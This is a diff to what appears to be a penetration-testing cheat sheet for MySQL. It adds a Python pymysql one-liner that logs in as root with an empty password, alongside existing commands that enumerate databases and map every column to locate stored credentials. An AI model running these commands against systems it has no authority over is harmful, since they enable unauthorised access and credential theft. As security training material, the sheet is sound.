@@ -227,6 +227,10 @@ mysql -h $IP -u root --password="" -e "SHOW DATABASES;"
 # Universal schema reconnaissance query for tables and columns
 #> Maps every table/column of every application database in a single query: find at once where to look for credentials
 mysql -h $IP -u $USER -p$PASS -e "SELECT table_schema, table_name, column_name FROM information_schema.columns WHERE table_schema NOT IN ('information_schema','mysql','performance_schema','sys');"
+
+# If the mysql client isn't installed on your box: Python3 one-liner with pymysql
+#> pymysql is often already present (a common dependency of Python web apps): no need to apt install mysql-client
+python3 -c "import pymysql,sys; c=pymysql.connect(host='$IP',user='root',password=''); cur=c.cursor(); cur.execute('SHOW DATABASES;'); [print(r) for r in cur.fetchall()]"
 ```
 
 ---
